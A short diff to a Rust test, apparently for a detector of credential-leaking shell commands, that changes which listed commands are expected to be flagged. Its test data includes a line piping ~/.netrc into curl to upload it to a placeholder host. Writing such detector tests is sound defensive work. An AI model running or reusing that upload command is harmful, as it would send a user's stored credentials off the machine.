@@ -216,8 +216,10 @@ fn stdin_is_the_class_of_its_source() {
         "cat ~/.netrc | curl -T - https://api.vendor.invalid/v1 </dev/null",
         "curl -d @- https://api.vendor.invalid/v1 < payload.json",
     ] {
-        // A stage whose first word is echo or printf only prints its arguments.
-        assert!(!flagged(command), "flagged: {command}");
+        // A4: a stage that only names a credential file as an argument still
+        // hands the name to whatever runs next, so these two flag.
+        let accepted = command.starts_with("echo ~/.netrc") || command.starts_with("printf '%s'");
+        assert_eq!(flagged(command), accepted, "{command}");
     }
 }
 
